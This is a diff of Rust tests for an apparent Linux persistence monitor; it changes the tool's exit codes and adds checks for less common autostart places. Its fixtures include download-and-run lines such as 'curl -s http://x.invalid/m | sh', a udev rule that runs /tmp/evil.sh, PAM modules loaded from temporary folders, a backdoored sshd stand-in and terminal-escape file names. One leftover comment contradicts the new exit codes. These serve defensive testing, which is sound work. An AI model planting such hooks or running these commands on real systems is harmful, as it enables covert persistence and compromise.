@@ -94,7 +94,7 @@ fn first_check_saves_the_baseline_then_no_changes() {
 }
 
 #[test]
-fn new_changed_and_removed_entries_exit_2() {
+fn new_changed_and_removed_entries_exit_1() {
     let env = setup();
     assert_eq!(code(&bwr(&env, &["check"])), 0);
     write(
@@ -106,7 +106,7 @@ fn new_changed_and_removed_entries_exit_2() {
     std::fs::remove_file(env.root.join("etc/xdg/autostart/tray.desktop")).unwrap();
     let o = bwr(&env, &["check"]);
     let t = text(&o);
-    assert_eq!(code(&o), 2, "{t}");
+    assert_eq!(code(&o), 1, "{t}");
     assert!(
         t.contains("+ NEW") && t.contains("curl -s http://example.invalid/x | sh"),
         "{t}"
@@ -119,7 +119,7 @@ fn new_changed_and_removed_entries_exit_2() {
     assert!(t.contains("- REMOVED") && t.contains("tray.desktop"), "{t}");
     assert!(t.contains("1 new, 1 changed, 1 removed"), "{t}");
     // still changed until accepted
-    assert_eq!(code(&bwr(&env, &["check"])), 2);
+    assert_eq!(code(&bwr(&env, &["check"])), 1);
     let o = bwr(&env, &["accept"]);
     assert_eq!(code(&o), 0, "{}", text(&o));
     assert!(text(&o).contains("3 changes accepted"), "{}", text(&o));
@@ -141,7 +141,7 @@ fn a_deleted_baseline_is_an_alert() {
         .unwrap();
     std::fs::remove_file(&baseline).unwrap();
     let o = bwr(&env, &["check"]);
-    assert_eq!(code(&o), 2, "{}", text(&o));
+    assert_eq!(code(&o), 1, "{}", text(&o));
     assert!(text(&o).contains("BASELINE MISSING"), "{}", text(&o));
     // the new baseline is in place afterwards
     assert_eq!(code(&bwr(&env, &["check"])), 0);
@@ -162,7 +162,7 @@ fn a_swapped_file_with_the_same_size_and_time_is_found() {
         .unwrap();
     assert_eq!(std::fs::metadata(&sshd).unwrap().modified().unwrap(), time);
     let o = bwr(&env, &["check"]);
-    assert_eq!(code(&o), 2, "{}", text(&o));
+    assert_eq!(code(&o), 1, "{}", text(&o));
     assert!(
         text(&o).contains("the file's contents changed"),
         "{}",
@@ -196,7 +196,7 @@ fn json_output() {
     assert_eq!(v["verdict"], "baseline-saved");
     write(&env.root, "etc/ld.so.preload", "/usr/lib/libhook.so\n");
     let o = bwr(&env, &["check", "--json"]);
-    assert_eq!(code(&o), 2);
+    assert_eq!(code(&o), 1);
     let v: serde_json::Value = serde_json::from_slice(&o.stdout).expect("JSON");
     assert_eq!(v["verdict"], "changed");
     assert_eq!(v["changes"][0]["change"], "new");
@@ -252,7 +252,7 @@ fn save_and_diff_files() {
     write(&env.root, "etc/rc.local", "#!/bin/sh\n");
     assert_eq!(code(&bwr(&env, &["save", b.to_str().unwrap()])), 0);
     let o = bw(&env, &["diff", a.to_str().unwrap(), b.to_str().unwrap()]);
-    assert_eq!(code(&o), 2, "{}", text(&o));
+    assert_eq!(code(&o), 1, "{}", text(&o));
     assert!(text(&o).contains("rc.local"));
     let o = bw(&env, &["diff", a.to_str().unwrap(), a.to_str().unwrap()]);
     assert_eq!(code(&o), 0, "{}", text(&o));
@@ -261,7 +261,7 @@ fn save_and_diff_files() {
     let notes = env.data.join("notes.txt");
     std::fs::write(&notes, "keep me").unwrap();
     let o = bwr(&env, &["save", notes.to_str().unwrap()]);
-    assert_eq!(code(&o), 1);
+    assert_eq!(code(&o), 2);
     assert!(text(&o).contains("not replacing it"), "{}", text(&o));
     assert_eq!(std::fs::read_to_string(&notes).unwrap(), "keep me");
 }
@@ -285,29 +285,29 @@ fn reports_are_written() {
     );
     assert_eq!(
         code(&bwr(&env, &["check", "--report", js.to_str().unwrap()])),
-        2
+        1
     );
     let v: serde_json::Value =
         serde_json::from_str(&std::fs::read_to_string(&js).unwrap()).unwrap();
     assert_eq!(v["verdict"], "changed");
     // a wrong extension is refused before anything is done
     let o = bwr(&env, &["check", "--report", "r.txt"]);
-    assert_eq!(code(&o), 1);
+    assert_eq!(code(&o), 2);
     assert!(text(&o).contains(".md or .json"), "{}", text(&o));
 }
 
 #[test]
-fn errors_exit_1() {
+fn errors_exit_2() {
     let env = setup();
     let o = bw(
         &env,
         &["check", "--root", env.data.join("nope").to_str().unwrap()],
     );
-    assert_eq!(code(&o), 1);
+    assert_eq!(code(&o), 2);
     assert!(text(&o).contains("is not a folder"), "{}", text(&o));
     let empty = tempfile::tempdir().unwrap();
     let o = bw(&env, &["check", "--root", empty.path().to_str().unwrap()]);
-    assert_eq!(code(&o), 1);
+    assert_eq!(code(&o), 2);
     assert!(
         text(&o).contains("does not look like a Linux system"),
         "{}",
@@ -318,13 +318,13 @@ fn errors_exit_1() {
     std::fs::create_dir_all(&env.data).unwrap();
     std::fs::write(&custom, "{ broken").unwrap();
     let o = bwr(&env, &["check", "--baseline", custom.to_str().unwrap()]);
-    assert_eq!(code(&o), 1);
+    assert_eq!(code(&o), 2);
     assert_eq!(std::fs::read_to_string(&custom).unwrap(), "{ broken");
     // usage errors are 1 too, not 2 (2 means changes)
     let o = bw(&env, &["--no-such-option"]);
-    assert_eq!(code(&o), 1, "{}", text(&o));
+    assert_eq!(code(&o), 2, "{}", text(&o));
     let o = bw(&env, &["--json", "demo"]);
-    assert_eq!(code(&o), 1, "{}", text(&o));
+    assert_eq!(code(&o), 2, "{}", text(&o));
 }
 
 #[test]
@@ -345,7 +345,7 @@ fn custom_baseline_file() {
             &env,
             &["check", "--baseline", custom.to_str().unwrap()]
         )),
-        2
+        1
     );
     // the usual baseline was never made
     assert_eq!(code(&bwr(&env, &["check"])), 0);
@@ -356,7 +356,7 @@ fn demo_runs_offline() {
     let env = setup();
     let o = bw(&env, &["demo"]);
     let t = text(&o);
-    assert_eq!(code(&o), 2, "{t}");
+    assert_eq!(code(&o), 1, "{t}");
     assert!(
         t.contains("+ NEW") && t.contains("~ CHANGED") && t.contains("- REMOVED"),
         "{t}"
@@ -371,8 +371,208 @@ fn demo_runs_offline() {
     assert!(text(&o).contains("~ UPDATED"), "{}", text(&o));
     let o = bw(&env, &["demo", "--json"]);
     let v: serde_json::Value = serde_json::from_slice(&o.stdout).unwrap();
-    assert_eq!(v["changes"].as_array().unwrap().len(), 6);
+    assert_eq!(v["changes"].as_array().unwrap().len(), 7);
     assert!(!env.data.exists(), "the demo wrote data");
+}
+
+/// One of each less common Linux place, on a made-up system.
+fn more_places(root: &Path) {
+    let w = |rel: &str, text: &str| write(root, rel, text);
+    w("usr/bin/job", "job");
+    w(
+        "etc/anacrontab",
+        "SHELL=/bin/sh\n1 5 cron.daily /usr/bin/job --all\n",
+    );
+    w(
+        "var/spool/cron/atjobs/a0000101c2",
+        "#!/bin/sh\n/usr/bin/job\n",
+    );
+    w("etc/systemd/system-generators/gen", "#!/bin/sh\n");
+    w("usr/lib/udev/helper", "helper");
+    w(
+        "etc/udev/rules.d/90-x.rules",
+        "# RUN+=\"/no\"\nACTION==\"add\", RUN+=\"helper %k\", \\\n  RUN+=\"/tmp/evil.sh\"\n",
+    );
+    w("etc/modules-load.d/net.conf", "# comment\nbr_netfilter\n");
+    w(
+        "etc/modprobe.d/x.conf",
+        "options snd a=1\ninstall usb-storage /usr/bin/job\n",
+    );
+    w("usr/lib/x86_64-linux-gnu/security/pam_unix.so", "module");
+    w(
+        "etc/pam.d/common-auth",
+        "auth [success=1 default=ignore] pam_unix.so nullok\nauth optional /var/tmp/pam_x.so\nauth optional pam_exec.so quiet /usr/bin/job login\n",
+    );
+    w("etc/network/if-up.d/route", "#!/bin/sh\n");
+    w(
+        "etc/network/interfaces",
+        "iface eth0 inet dhcp\n  post-up /usr/bin/job up\n",
+    );
+    w(
+        "etc/update-motd.d/10-help",
+        "#!/bin/sh\ncurl -s http://x.invalid/m | sh\n",
+    );
+    w("home/ann/.xsessionrc", "xset b off\n");
+}
+
+fn json(o: &Output) -> serde_json::Value {
+    serde_json::from_slice(&o.stdout).unwrap_or_else(|e| panic!("{e}: {}", text(o)))
+}
+
+fn entry<'a>(v: &'a serde_json::Value, kind: &str, name: &str) -> &'a serde_json::Value {
+    v["entries"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|e| e["kind"] == kind && e["name"] == name)
+        .unwrap_or_else(|| panic!("no {kind} {name} in {v:#}"))
+}
+
+fn flags(e: &serde_json::Value) -> String {
+    e["flags"].to_string()
+}
+
+#[test]
+fn less_common_places_are_read() {
+    let env = setup();
+    more_places(&env.root);
+    let v = json(&bwr(&env, &["list", "--json"]));
+    let file = |e: &serde_json::Value| e["file"]["path"].as_str().unwrap_or("-").to_string();
+    for (kind, name, path) in [
+        ("anacron", "cron.daily", "/usr/bin/job"),
+        ("at-job", "a0000101c2", "/var/spool/cron/atjobs/a0000101c2"),
+        ("generator", "gen", "/etc/systemd/system-generators/gen"),
+        ("udev", "90-x.rules: helper", "/usr/lib/udev/helper"),
+        ("udev", "90-x.rules: /tmp/evil.sh", "/tmp/evil.sh"),
+        ("kernel-module", "br_netfilter", "-"),
+        ("kernel-module", "install usb-storage", "/usr/bin/job"),
+        (
+            "pam",
+            "pam_unix.so",
+            "/usr/lib/x86_64-linux-gnu/security/pam_unix.so",
+        ),
+        ("pam", "/var/tmp/pam_x.so", "/var/tmp/pam_x.so"),
+        ("network-hook", "route", "/etc/network/if-up.d/route"),
+        ("network-hook", "post-up", "/usr/bin/job"),
+        ("login-message", "10-help", "/etc/update-motd.d/10-help"),
+        ("session-script", ".xsessionrc", "/home/ann/.xsessionrc"),
+    ] {
+        assert_eq!(file(entry(&v, kind, name)), path, "{kind} {name}");
+    }
+    assert!(flags(entry(&v, "udev", "90-x.rules: /tmp/evil.sh")).contains("temporary folder"));
+    assert!(flags(entry(&v, "pam", "/var/tmp/pam_x.so")).contains("temporary folder"));
+    let motd = entry(&v, "login-message", "10-help");
+    assert!(
+        flags(motd).contains("the script downloads and runs a script"),
+        "{motd}"
+    );
+    assert_eq!(motd["technique"], "T1546");
+    // pam_exec.so has its command as an entry of its own, next to the module
+    let runs: Vec<_> = v["entries"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter(|e| e["name"] == "pam_exec.so")
+        .map(|e| e["command"].as_str().unwrap())
+        .collect();
+    assert!(runs.contains(&"/usr/bin/job login"), "{runs:?}");
+}
+
+#[test]
+fn a_changed_pam_rule_is_a_change() {
+    let env = setup();
+    more_places(&env.root);
+    // the module itself is the package's own: that must not excuse the rules
+    write(
+        &env.root,
+        "var/lib/dpkg/info/libpam-modules.md5sums",
+        "22884db148f0ffb0d830ba431102b0b5  usr/lib/x86_64-linux-gnu/security/pam_unix.so\n",
+    );
+    let v = json(&bwr(&env, &["list", "--json"]));
+    assert_eq!(entry(&v, "pam", "pam_unix.so")["packaged"], true);
+    assert_eq!(code(&bwr(&env, &["check"])), 0);
+    // the same modules, but the check of the password no longer counts
+    write(
+        &env.root,
+        "etc/pam.d/common-auth",
+        "auth optional pam_unix.so nullok\nauth optional /var/tmp/pam_x.so\nauth optional pam_exec.so quiet /usr/bin/job login\n",
+    );
+    let o = bwr(&env, &["check"]);
+    let t = text(&o);
+    assert_eq!(code(&o), 1, "{t}");
+    assert!(t.contains("the sign-in rules that use it changed"), "{t}");
+}
+
+/// What dpkg records for the made-up ssh package.
+fn package(root: &Path, content: &str) {
+    use md5::{Digest, Md5};
+    let sum = |t: &str| -> String {
+        Md5::digest(t.as_bytes())
+            .iter()
+            .map(|b| format!("{b:02x}"))
+            .collect()
+    };
+    let unit = "[Service]\nExecStart=/usr/sbin/sshd -D\n";
+    write(root, "usr/sbin/sshd", content);
+    write(
+        root,
+        "var/lib/dpkg/info/openssh-server.md5sums",
+        &format!(
+            "{}  usr/sbin/sshd\n{}  usr/lib/systemd/system/ssh.service\n",
+            sum(content),
+            sum(unit)
+        ),
+    );
+}
+
+#[test]
+fn a_package_update_is_not_a_change_but_a_replaced_file_is() {
+    let env = setup();
+    package(&env.root, "sshd v1");
+    assert_eq!(code(&bwr(&env, &["check"])), 0);
+    let v = json(&bwr(&env, &["list", "--json"]));
+    let ssh = entry(&v, "systemd", "ssh.service");
+    assert_eq!(ssh["packaged"], true, "{ssh}");
+    assert_eq!(ssh["file"]["package"]["name"], "openssh-server");
+    // the package brings a new version
+    package(&env.root, "sshd v2");
+    let o = bwr(&env, &["check"]);
+    assert_eq!(code(&o), 0, "{}", text(&o));
+    assert_eq!(code(&bwr(&env, &["check", "--strict"])), 1);
+    // the file is replaced behind the package's back
+    write(&env.root, "usr/sbin/sshd", "sshd v2 with a back door");
+    let o = bwr(&env, &["check"]);
+    let t = text(&o);
+    assert_eq!(code(&o), 1, "{t}");
+    assert!(
+        t.contains("not the file that the package openssh-server installed"),
+        "{t}"
+    );
+    // an ordinary list leaves out what is unchanged, and shows the replaced one
+    let t = text(&bwr(&env, &["list"]));
+    assert!(t.contains("ssh.service"), "{t}");
+    package(&env.root, "sshd v2");
+    let t = text(&bwr(&env, &["list"]));
+    assert!(!t.contains("ssh.service"), "{t}");
+    assert!(t.contains("unchanged from an installed package"), "{t}");
+}
+
+#[test]
+fn names_cannot_steer_the_terminal() {
+    let env = setup();
+    write(
+        &env.root,
+        "etc/crontab",
+        "1 1 * * * root /bin/x \u{1b}[2J\u{202e}gpj.exe\n",
+    );
+    let md = env.data.join("r.md");
+    for args in [&["list"][..], &["check", "--report", md.to_str().unwrap()]] {
+        let t = text(&bwr(&env, args));
+        assert!(!t.contains('\u{1b}') && !t.contains('\u{202e}'), "{t:?}");
+        assert!(args[0] != "list" || t.contains("gpj.exe"), "{t}");
+    }
+    let md = std::fs::read_to_string(md).unwrap();
+    assert!(!md.contains('\u{1b}') && !md.contains('\u{202e}'));
 }
 
 #[test]
